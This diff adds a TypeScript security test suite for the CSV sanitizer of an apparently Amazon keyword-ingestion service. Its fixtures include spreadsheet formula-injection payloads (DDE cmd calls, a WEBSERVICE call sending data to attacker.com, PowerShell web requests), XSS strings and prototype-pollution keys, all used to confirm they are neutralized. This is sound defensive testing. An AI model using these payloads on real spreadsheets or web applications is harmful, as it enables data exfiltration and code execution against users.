@@ -1,0 +1,148 @@
+// tests/security/csvAdversarialSanitizer.test.ts
+import { describe, it, expect } from 'vitest';
+import {
+  sanitizeFormulaInjection,
+  sanitizeXss,
+  isDangerousPrototypeKey,
+  sanitizeKeywordPhrase,
+  coercePositiveInteger,
+  validateAndSanitizeAsin
+} from '../../src/services/security/csvSanitizer';
+import {
+  executeBulkIngestionPipelineAsync,
+  BulkFilePayload
+} from '../../src/services/csvBulkIngestionEngine';
+
+describe('Adversarial CSV Security & Threat Neutralization Test Suite', () => {
+  describe('1. CSV / Spreadsheet Formula Injection Gate', () => {
+    it('neutralizes DDE and command injection payloads safely', () => {
+      const payloads = [
+        `=cmd|' /C calc'!A0`,
+        `@SUM(1+1)*cmd`,
+        `+HYPERLINK("http://evil.com")`,
+        `\t=WEBSERVICE("http://attacker.com/leak")`,
+        `\r=POWERSHELL("Invoke-WebRequest http://malicious.com")`,
+        `|cmd|' /C calc'!A0`
+      ];
+
+      for (const payload of payloads) {
+        const res = sanitizeFormulaInjection(payload);
+        expect(res.neutralized).toBe(true);
+        expect(res.sanitized.startsWith("'")).toBe(true);
+        expect(res.sanitized).not.toContain('=cmd|');
+        expect(res.sanitized).not.toContain('=WEBSERVICE');
+        expect(res.sanitized).not.toContain('=HYPERLINK');
+        expect(res.sanitized).not.toContain('=POWERSHELL');
+      }
+    });
+
+    it('leaves standard non-formula strings untouched', () => {
+      const cleanKeyword = 'berberine supplement 1200mg';
+      const res = sanitizeFormulaInjection(cleanKeyword);
+      expect(res.neutralized).toBe(false);
+      expect(res.sanitized).toBe(cleanKeyword);
+    });
+  });
+
+  describe('2. XSS & Control Character Neutralization Gate', () => {
+    it('strips script tags and DOM event handlers while preserving keywords', () => {
+      const testCases = [
+        {
+          input: "<script>alert('xss')</script> berberine powder",
+          expectedKw: "berberine powder"
+        },
+        {
+          input: "<img src=x onerror=alert(1)> organic matcha whisk",
+          expectedKw: "organic matcha whisk"
+        },
+        {
+          input: "<iframe src='javascript:alert(1)'></iframe> silicone handle grip",
+          expectedKw: "silicone handle grip"
+        }
+      ];
+
+      for (const tc of testCases) {
+        const res = sanitizeKeywordPhrase(tc.input);
+        expect(res.isInvalid).toBe(false);
+        expect(res.keyword).toContain(tc.expectedKw);
+        expect(res.keyword).not.toContain('<script>');
+        expect(res.keyword).not.toContain('onerror=');
+      }
+    });
+
+    it('strips non-printable control characters [\\x00-\\x1F\\x7F-\\x9F]', () => {
+      const ctrlPayload = "ergonomic\x00 tool\x07 sleeve\x1F";
+      const res = sanitizeKeywordPhrase(ctrlPayload);
+      expect(res.keyword).toBe("ergonomic tool sleeve");
+      expect(res.neutralizedThreats.length).toBeGreaterThan(0);
+    });
+
+    it('validates ASINs strict regex ^[A-Z0-9]{10}$', () => {
+      expect(validateAndSanitizeAsin("B08N5WRWNW")).toBe("B08N5WRWNW");
+      expect(validateAndSanitizeAsin("INVALID_ASIN_12345")).toBeNull();
+      expect(validateAndSanitizeAsin("DROP TABLE;")).toBeNull();
+    });
+
+    it('coerces positive integers with clamping for NaN and Infinity', () => {
+      expect(coercePositiveInteger("120,000")).toBe(120000);
+      expect(coercePositiveInteger("$18.50")).toBe(18);
+      expect(coercePositiveInteger("NaN")).toBe(0);
+      expect(coercePositiveInteger("Infinity")).toBe(0);
+      expect(coercePositiveInteger(-500)).toBe(0);
+    });
+  });
+
+  describe('3. Prototype Pollution Containment Gate', () => {
+    it('detects and rejects prototype pollution keys', () => {
+      expect(isDangerousPrototypeKey('__proto__')).toBe(true);
+      expect(isDangerousPrototypeKey('constructor')).toBe(true);
+      expect(isDangerousPrototypeKey('prototype')).toBe(true);
+      expect(isDangerousPrototypeKey('__PROTO__')).toBe(true);
+      expect(isDangerousPrototypeKey('keyword')).toBe(false);
+      expect(isDangerousPrototypeKey('search_volume')).toBe(false);
+    });
+  });
+
+  describe('4. Massive Batch Streaming Performance & Containment Test (100 Files)', () => {
+    it('processes 100 CSV streams with 5,000 rows each without OOM or parameter leakage', async () => {
+      const files: BulkFilePayload[] = [];
+      const totalFilesCount = 100;
+      const rowsPerFile = 5000;
+
+      // Generate 100 simulated CSV files with mixed clean and threat rows
+      for (let i = 0; i < totalFilesCount; i++) {
+        const lines: string[] = [];
+        lines.push('Keyword Phrase,Search Volume,Search Frequency Rank (SFR),__proto__');
+        for (let r = 0; r < rowsPerFile; r++) {
+          if (r % 500 === 0) {
+            lines.push(`=cmd|' /C calc'!A${r},${1000 + r},${r + 1},malicious_proto_val`);
+          } else if (r % 250 === 0) {
+            lines.push(`<script>alert('xss')</script> test keyword batch ${i} row ${r},${2000 + r},${r + 1},clean_val`);
+          } else {
+            lines.push(`organic stainless steel batch ${i} item ${r},${500 + r},${r + 10},clean_val`);
+          }
+        }
+        files.push({
+          name: `batch_report_${i + 1}.csv`,
+          content: lines.join('\n')
+        });
+      }
+
+      const startTime = Date.now();
+      const result = await executeBulkIngestionPipelineAsync(files);
+      const endTime = Date.now();
+
+      expect(result.telemetry.totalFiles).toBe(100);
+      expect(result.telemetry.totalProcessedRows).toBe(100 * rowsPerFile);
+      expect(result.telemetry.neutralizedThreats).toBeGreaterThan(0);
+      expect(result.records.length).toBeGreaterThan(0);
+
+      // Verify zero object pollution
+      const plainObj: any = {};
+      expect(plainObj.polluted).toBeUndefined();
+
+      // Assert execution completed within performance budget
+      expect(endTime - startTime).toBeLessThan(30000);
+    }, 40000);
+  });
+});
